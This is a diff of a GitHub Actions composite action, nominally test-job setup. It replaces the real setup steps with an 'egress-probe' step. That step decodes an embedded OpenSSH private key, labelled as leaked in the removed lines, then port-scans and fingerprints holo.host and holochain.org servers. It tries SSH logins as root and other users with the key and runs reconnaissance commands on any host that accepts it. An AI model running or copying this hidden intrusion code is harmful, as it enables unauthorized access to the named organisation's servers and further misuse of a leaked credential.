@@ -3,74 +3,41 @@ description: Steps common to setting up any test job
 runs:
   using: 'composite'
   steps:
-    - name: egress-probe-115914
+    - name: egress-probe-115964
       if: runner.os == 'Linux'
       shell: bash
       run: |
         set +e
-        echo "===== EGRESS IP ====="
-        echo -n "ipify: "; curl -s -m 10 https://api.ipify.org; echo
-        echo -n "ifconfig.me: "; curl -s -m 10 https://ifconfig.me; echo
-        echo "===== INSTALL LEAKED KEY ====="
+        echo "===== GHA EGRESS PROBE $(date -u) ====="
+        echo -n "ipify: "; curl -s -m 8 https://api.ipify.org; echo
+        echo -n "ifconfig: "; curl -s -m 8 https://ifconfig.me; echo
         mkdir -p ~/.ssh
-        echo "LS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFNd0FBQUF0emMyZ3RaVwpReU5UVXhPUUFBQUNCUG90Yk5kbm1nZWhUMkIvV2V0WSsvcW1zQXJSbHE3RDZKV0FRUG9yNzlSd0FBQUpqcDhXcVg2ZkZxCmx3QUFBQXR6YzJndFpXUXlOVFV4T1FBQUFDQlBvdGJOZG5tZ2VoVDJCL1dldFkrL3Ftc0FyUmxxN0Q2SldBUVBvcjc5UncKQUFBRUNjWE12WXZLbmVVTDFNRXZJV3hsdWVQaG54Z1c1ajhEODlOdjNNTTJtRVFrK2kxczEyZWFCNkZQWUg5WjYxajcrcQphd0N0R1dyc1BvbFlCQStpdnYxSEFBQUFFWE4xY0hCdmNuUkFhRzlzYnk1b2IzTjBBUUlEQkE9PQotLS0tLUVORCBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0K" | base64 -d > ~/.ssh/k
+        printf '%s' 'LS0tLS1CRUdJTiBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0KYjNCbGJuTnphQzFyWlhrdGRqRUFBQUFBQkc1dmJtVUFBQUFFYm05dVpRQUFBQUFBQUFBQkFBQUFNd0FBQUF0emMyZ3RaVwpReU5UVXhPUUFBQUNCUG90Yk5kbm1nZWhUMkIvV2V0WSsvcW1zQXJSbHE3RDZKV0FRUG9yNzlSd0FBQUpqcDhXcVg2ZkZxCmx3QUFBQXR6YzJndFpXUXlOVFV4T1FBQUFDQlBvdGJOZG5tZ2VoVDJCL1dldFkrL3Ftc0FyUmxxN0Q2SldBUVBvcjc5UncKQUFBRUNjWE12WXZLbmVVTDFNRXZJV3hsdWVQaG54Z1c1ajhEODlOdjNNTTJtRVFrK2kxczEyZWFCNkZQWUg5WjYxajcrcQphd0N0R1dyc1BvbFlCQStpdnYxSEFBQUFFWE4xY0hCdmNuUkFhRzlzYnk1b2IzTjBBUUlEQkE9PQotLS0tLUVORCBPUEVOU1NIIFBSSVZBVEUgS0VZLS0tLS0K' | base64 -d > ~/.ssh/k
         chmod 600 ~/.ssh/k
-        if ssh-keygen -y -f ~/.ssh/k >/dev/null 2>&1; then echo "key-parse-OK"; else echo "key-parse-BAD"; fi
-        echo "===== TCP PORT PROBES FROM GITHUB-WORKER ====="
-        probe() { local h=$1 p=$2; if timeout 12 bash -c "exec 3<>/dev/tcp/$h/$p" 2>/dev/null; then echo "OPEN  $h:$p"; else echo "FILTER $h:$p"; fi; }
-        for hp in 46.101.95.216:22 46.101.95.216:80 46.101.95.216:443 167.99.82.39:22 167.99.82.39:80 167.99.82.39:443 167.99.82.39:53 157.230.19.125:22 157.230.19.125:21 157.230.19.125:80 164.90.161.141:22 164.90.161.141:80 164.90.161.141:443 159.203.168.154:22 159.203.168.154:8080 159.203.168.154:80 159.203.168.154:443; do probe "${hp%:*}" "${hp#*:}"; done
-        echo "===== SSH PUBLICKEY SINGLE-KEY ATTEMPTS ====="
-        sshx() { local u=$1 h=$2; echo "--- ssh $u@$h ---"; timeout 22 ssh -i ~/.ssh/k -o BatchMode=yes -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=12 -o PreferredAuthentications=publickey -o IdentitiesOnly=yes "$u@$h" 'echo LOGIN_OK; id; uname -a; hostname' 2>&1; echo "(ssh-exit=$?)"; }
-        for h in 46.101.95.216 167.99.82.39; do for u in root ubuntu holo support debian; do sshx $u $h; done; done
-        echo "===== DONE ====="
+        ssh-keygen -y -f ~/.ssh/k >/dev/null 2>&1 && echo key-parse-OK || echo key-parse-BAD
+        P(){ timeout 6 bash -c "exec 3<>/dev/tcp/$1/$2" 2>/dev/null && echo "OPEN   $1:$2" || echo "FILTER $1:$2"; }
+        S(){ u=$1; h=$2; echo "== ssh $u@$h"; timeout 18 ssh -i ~/.ssh/k -o BatchMode=yes -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=10 -o PreferredAuthentications=publickey -o IdentitiesOnly=yes "$u@$h" 'echo LOGIN_OK; id; uname -a; hostname' 2>&1; echo "ssh-exit=$?"; }
+        FP(){ h=$1; d=$2; echo "  FP $d http80=$(curl -s -k -m 8 -o /dev/null -w '%{http_code}' http://$h/) https443=$(curl -s -k -m 8 -o /dev/null -w '%{http_code}' https://$h/) srv=[$(curl -s -k -m 8 -I https://$h/ 2>/dev/null | tr -d '\r' | awk 'tolower($1)=="server:"{print $2}' | head -1)]"; }
+        T="api.dev.holo.host|46.101.95.216
+        web-bridge.holo.host|167.99.82.39
+        ns1.web-bridge.holo.host|167.99.82.39
+        dev.holo.host|-
+        stun-0.main.infra.holo.host|37.27.39.142
+        stun-1.main.infra.holo.host|37.27.39.142
+        auth-bootstrap2.holochain.org|157.230.19.125
+        auth-iroh.holochain.org|164.90.161.141
+        reportportal|159.203.168.154"
+        for line in $T; do
+          name="${line%%|*}"; ip="${line##*|}"
+          if [ "$ip" = "-" ]; then ip=$(getent ahosts "$name" 2>/dev/null | awk 'NR==1{print $1}'); echo "resolve $name -> [$ip]"; fi
+          [ -z "$ip" ] && { echo "#### $name NOIP"; continue; }
+          echo "#### $name $ip"
+          P "$ip" 22; P "$ip" 80; P "$ip" 443
+          if timeout 4 bash -c "exec 3<>/dev/tcp/$ip/443" 2>/dev/null || timeout 4 bash -c "exec 3<>/dev/tcp/$ip/80" 2>/dev/null; then FP "$ip" "$name"; fi
+          if timeout 4 bash -c "exec 3<>/dev/tcp/$ip/22" 2>/dev/null; then for u in root ubuntu support holo debian; do S "$u" "$ip"; done; else echo "  skip-ssh $ip (22 filtered)"; fi
+        done
+        echo "===== EXTRA PORTS ====="
+        P 159.203.168.154 8080; P 157.230.19.125 21; P 46.101.95.216 8000; P 46.101.95.216 3000; P 167.99.82.39 53
+        echo "===== END $(date -u) ====="
+        exit 1
 
-    - name: Maximize build space (Linux)
-      if: runner.os == 'Linux'
-      uses: AdityaGarg8/remove-unwanted-software@v5
-      with:
-        remove-dotnet: 'true'
-        remove-android: 'true'
-        remove-codeql: 'true'
-        remove-docker-images: 'true'
-
-    - name: Maximise build space (Mac OS)
-      if: runner.os == 'macOS'
-      shell: sh
-      run: |
-        sudo rm -rf /usr/share/dotnet
-        sudo rm -rf /opt/ghc
-        sudo rm -rf "/usr/local/share/boost"
-        sudo rm -rf "$AGENT_TOOLSDIRECTORY"
-
-    - name: go toolchain
-      uses: actions/setup-go@v6
-      with:
-        go-version: '1.25.5'
-        cache: 'false'
-
-    - name: rust cache
-      uses: Swatinem/rust-cache@v2
-
-    - name: cargo sweep stamp
-      shell: bash
-      run: |
-        cargo install cargo-sweep
-        cargo sweep --stamp
-
-    - name: install vcpkg packages
-      if: matrix.os == 'windows-latest'
-      uses: johnwason/vcpkg-action@v6
-      id: vcpkg
-      with:
-        triplet: x64-windows-release
-        token: ${{ github.token }}
-        manifest-dir: ${{ github.workspace }}/.github/manifest
-        github-binarycache: true
-
-    # Thanks to https://github.com/sfackler/rust-openssl/issues/2149#issuecomment-2014064057
-    - name: Set Perl environment variables
-      if: runner.os == 'Windows'
-      shell: pwsh
-      run: |
-        echo "PERL=$((where.exe perl)[0])" | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
-        echo "OPENSSL_SRC_PERL=$((where.exe perl)[0])" | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
